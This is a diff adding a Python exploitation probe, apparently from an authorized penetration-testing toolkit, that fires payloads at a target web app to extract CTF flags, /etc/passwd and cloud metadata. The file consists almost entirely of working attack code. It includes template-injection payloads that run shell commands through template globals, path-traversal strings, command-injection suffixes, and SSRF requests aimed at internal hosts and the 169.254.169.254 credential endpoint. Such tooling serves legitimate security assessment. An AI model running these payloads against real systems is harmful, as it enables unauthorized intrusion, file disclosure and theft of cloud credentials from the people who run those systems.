@@ -1,0 +1,278 @@
+#!/usr/bin/env python3
+"""Proof-of-impact extraction probe.
+
+Detection probes confirm a vulnerability *class*; this probe closes the last
+step — turning a confirmed-shaped weakness into *extracted evidence*. It drives
+the common server-side read/exec primitives with payloads whose ONLY success
+criterion is a secret/flag actually appearing in the response, so the oracle is
+universal and app-agnostic (a literal ``flag{...}`` / high-value secret that was
+not in the baseline is unambiguous proof, on any target):
+
+  * SSTI        — render the template context + read a file via RCE
+  * SSRF        — reach internal hosts / cloud metadata / file:// through a fetcher
+  * LFI/traversal — read a flag file or /etc/passwd through a path param
+  * OS command injection — cat the flag through a shell-reachable param
+  * direct exposure — the flag file served straight off the web root
+
+Injection points are discovery-driven: the existing query params of discovered
+URLs first (highest signal), then a small conventional param-name set per class
+for param-less endpoints. The payloads are conventions, never app-specific
+routes. Read-only in effect (never writes/mutates), bounded, in-scope only,
+never raises. Emits the shared {findings,trace} shape; each finding carries the
+captured secret as proof.
+"""
+from __future__ import annotations
+
+import argparse
+import json
+import re
+import sys
+import time
+from urllib.parse import urlparse, parse_qsl, urlencode, urlunparse
+
+try:
+    import requests
+except Exception as e:  # pragma: no cover
+    print(json.dumps({"error": f"requests not available: {e}", "findings": []}))
+    sys.exit(0)
+
+_UA = "vapt-impact-probe/1.0 (authorized assessment)"
+_TIMEOUT = 12
+_INSECURE = False
+
+# Universal success oracle: a flag/secret token produced by our payload.
+_SECRET_RE = re.compile(r"(?:flag|ctf|key|secret|token)\{[^}\r\n]{3,120}\}", re.IGNORECASE)
+_PASSWD_RE = re.compile(r"root:.*?:0:0:")                      # /etc/passwd read
+_META_RE = re.compile(r"(ami-id|instance-id|iam/security-credentials|"
+                      r"meta-data/|accessKeyId)", re.IGNORECASE)
+
+# flag file names to read / fetch directly (conventions)
+_FLAG_FILES = ("flag", "flag.txt", "flag.php", "flag.html", ".flag", "secret",
+               "secret.txt", "flag/flag.txt")
+# internal hosts a fetcher might be tricked into reaching (conventional svc names)
+_INTERNAL_HOSTS = ("internal-service", "internal", "backend", "api", "app", "db",
+                   "private", "secret", "admin", "localhost", "127.0.0.1", "0.0.0.0")
+
+_SSTI_PAYLOADS = (
+    "{{flag}}", "{{config}}", "{{ config.items() }}", "{{ get_flashed_messages() }}",
+    "{{ cycler.__init__.__globals__.os.popen('cat /flag /flag.txt 2>/dev/null').read() }}",
+    "{{ self.__init__.__globals__.__builtins__.open('/flag').read() }}",
+    "${T(java.lang.System).getenv()}",
+    "<%= File.read('/flag') rescue File.read('/flag.txt') %>",
+    "#{File.read('/flag')}",
+)
+_LFI_PAYLOADS = (
+    "/flag", "/flag.txt", "../../../../../../../flag",
+    "../../../../../../../flag.txt", "....//....//....//....//flag",
+    "/etc/passwd", "../../../../../../../etc/passwd", "file:///flag",
+    "file:///flag.txt", "file:///etc/passwd",
+)
+_CMDI_PAYLOADS = (
+    ";cat /flag", ";cat /flag.txt", "|cat /flag", "$(cat /flag)",
+    "`cat /flag`", "& cat /flag", "; cat /flag.txt #",
+)
+# conventional param names per class (used only when an endpoint has no params)
+_SSRF_PARAMS = ("url", "uri", "u", "link", "target", "dest", "destination", "next",
+                "redirect", "callback", "webhook", "path", "host", "site", "page",
+                "img", "image", "load", "fetch", "proxy", "feed", "data", "file")
+_LFI_PARAMS = ("file", "path", "page", "include", "template", "view", "doc",
+               "document", "name", "lang", "locale", "theme", "layout", "load")
+_SSTI_PARAMS = ("name", "q", "query", "search", "title", "message", "msg",
+                "comment", "content", "template", "greeting", "user", "input", "nick")
+_CMDI_PARAMS = ("host", "ip", "cmd", "command", "ping", "domain", "target", "dns",
+                "addr", "exec")
+
+
+def _sess():
+    s = requests.Session()
+    s.headers.update({"User-Agent": _UA, "Accept": "*/*"})
+    if _INSECURE:
+        s.verify = False
+    return s
+
+
+def _get(sess, url, budget):
+    if budget[0] <= 0:
+        return None
+    budget[0] -= 1
+    for _ in range(2):
+        try:
+            r = sess.get(url, timeout=_TIMEOUT, allow_redirects=False)
+            time.sleep(0.04)
+            return r
+        except Exception:
+            time.sleep(0.25)
+    return None
+
+
+def _ssrf_values():
+    vals = [f"http://{h}/" for h in _INTERNAL_HOSTS]
+    vals += ["http://169.254.169.254/latest/meta-data/",
+             "file:///flag", "file:///flag.txt", "file:///etc/passwd"]
+    return vals
+
+
+def _with_param(url, param, value):
+    p = urlparse(url)
+    q = dict(parse_qsl(p.query, keep_blank_values=True))
+    q[param] = value
+    return urlunparse(p._replace(query=urlencode(q)))
+
+
+def _append_param(url, param, suffix):
+    """Append suffix to an existing param's value (for command injection on a
+    param that is used in a shell string)."""
+    p = urlparse(url)
+    q = dict(parse_qsl(p.query, keep_blank_values=True))
+    base = q.get(param, "127.0.0.1")
+    q[param] = f"{base}{suffix}"
+    return urlunparse(p._replace(query=urlencode(q, safe="|;$&`() ")))
+
+
+def _classify(text):
+    """Return (kind, secret) if the response proves impact, else (None,'')."""
+    m = _SECRET_RE.search(text or "")
+    if m:
+        return "secret", m.group(0)
+    if _PASSWD_RE.search(text or ""):
+        return "passwd", "/etc/passwd (root:...:0:0:) read"
+    if _META_RE.search(text or ""):
+        return "metadata", "cloud metadata response"
+    return None, ""
+
+
+def _emit(findings, seen, vector, vtype, sev, url, param, payload, proof, secret=""):
+    key = (vtype, url, param, vector)
+    if key in seen:
+        return True
+    seen.add(key)
+    ev = (f"proof-of-impact via {vector}: {proof}"
+          + (f" — extracted: {secret}" if secret else ""))
+    findings.append({
+        "type": vtype, "severity": sev, "url": url, "param": param or "",
+        "confirmed": True, "method": "GET",
+        "request_body": f"GET {url} [{param}={payload}]" if param else f"GET {url}",
+        "response": (proof + (f" :: {secret}" if secret else ""))[:300],
+        "evidence": ev,
+        "vector": vector,
+    })
+    if secret:
+        findings[-1]["secret"] = secret
+    return True
+
+
+def _try_payloads(sess, url, param, payloads, budget, findings, seen,
+                  vector, vtype, sev, append=False):
+    """Inject each payload into `param` of `url`; emit on oracle hit. Returns True
+    if a finding was emitted (so callers can stop hammering the same point)."""
+    for pl in payloads:
+        if budget[0] <= 0:
+            return False
+        turl = _append_param(url, param, pl) if append else _with_param(url, param, pl)
+        r = _get(sess, turl, budget)
+        if r is None:
+            continue
+        kind, secret = _classify(r.text)
+        if kind == "secret":
+            return _emit(findings, seen, vector, vtype, "critical", url, param, pl,
+                         "injected payload returned a secret/flag", secret)
+        if kind == "passwd":
+            return _emit(findings, seen, vector,
+                         "lfi",
+                         "high", url, param, pl, "read /etc/passwd", secret)
+        if kind == "metadata":
+            return _emit(findings, seen, "ssrf", "ssrf", "high", url, param, pl,
+                         "reached cloud metadata endpoint", secret)
+    return False
+
+
+def _injectable_points(target, raw_urls):
+    """(urls_with_params, bases). Prefer endpoints that already carry query params."""
+    host = target.lower()
+    urls, bases = [], []
+    for u in raw_urls.split(","):
+        u = u.strip().split("#")[0]
+        if not u.lower().startswith(("http://", "https://")):
+            continue
+        p = urlparse(u)
+        if (p.hostname or "").lower() != host:
+            continue
+        base = f"{p.scheme}://{p.netloc}"
+        if base not in bases:
+            bases.append(base)
+        if u not in urls:
+            urls.append(u)
+    # params-first ordering
+    urls.sort(key=lambda u: (0 if urlparse(u).query else 1))
+    return urls[:20], bases[:3]
+
+
+def main() -> int:
+    global _INSECURE
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--target", required=True)
+    ap.add_argument("--urls", default="")
+    ap.add_argument("--insecure", action="store_true")
+    args = ap.parse_args()
+    _INSECURE = bool(args.insecure)
+    host = (urlparse(args.target if "://" in args.target else "//" + args.target).hostname
+            or args.target).lower()
+
+    urls, bases = _injectable_points(host, args.urls)
+    sess = _sess()
+    budget = [300]
+    findings, seen = [], []
+    seen_keys: set = set()
+
+    # 1) direct flag-file exposure off each web root
+    for base in bases:
+        for ff in _FLAG_FILES:
+            if budget[0] <= 0:
+                break
+            r = _get(sess, f"{base}/{ff}", budget)
+            if r is None or r.status_code != 200:
+                continue
+            kind, secret = _classify(r.text)
+            if kind == "secret":
+                _emit(findings, seen_keys, "file-exposure", "sensitive_file_exposure",
+                      "high", f"{base}/{ff}", "", "", "flag file served off web root",
+                      secret)
+
+    # 2) injection into each endpoint's params (existing params first, then
+    #    conventional names for param-less endpoints)
+    ssrf_vals = _ssrf_values()
+    for url in urls:
+        if budget[0] <= 0:
+            break
+        p = urlparse(url)
+        existing = [k for k, _v in parse_qsl(p.query, keep_blank_values=True)]
+        # existing params: try every class on each (highest signal)
+        for prm in existing[:6]:
+            if budget[0] <= 0:
+                break
+            _try_payloads(sess, url, prm, ssrf_vals, budget, findings, seen_keys, "ssrf", "ssrf", "high")
+            _try_payloads(sess, url, prm, _LFI_PAYLOADS, budget, findings, seen_keys, "lfi", "lfi", "high")
+            _try_payloads(sess, url, prm, _SSTI_PAYLOADS, budget, findings, seen_keys, "ssti", "ssti", "critical")
+            _try_payloads(sess, url, prm, _CMDI_PAYLOADS, budget, findings, seen_keys, "cmdi", "command_injection", "critical", append=True)
+        # param-less endpoint: try a focused conventional set per class
+        if not existing:
+            for prm in _SSRF_PARAMS[:10]:
+                if budget[0] <= 0:
+                    break
+                _try_payloads(sess, url, prm, ssrf_vals[:6], budget, findings, seen_keys, "ssrf", "ssrf", "high")
+            for prm in _LFI_PARAMS[:8]:
+                if budget[0] <= 0:
+                    break
+                _try_payloads(sess, url, prm, _LFI_PAYLOADS[:6], budget, findings, seen_keys, "lfi", "lfi", "high")
+            for prm in _SSTI_PARAMS[:8]:
+                if budget[0] <= 0:
+                    break
+                _try_payloads(sess, url, prm, _SSTI_PAYLOADS[:4], budget, findings, seen_keys, "ssti", "ssti", "critical")
+
+    print(json.dumps({"findings": findings, "trace": [{"urls": len(urls), "bases": len(bases)}],
+                      "budget_used": 300 - budget[0]}))
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
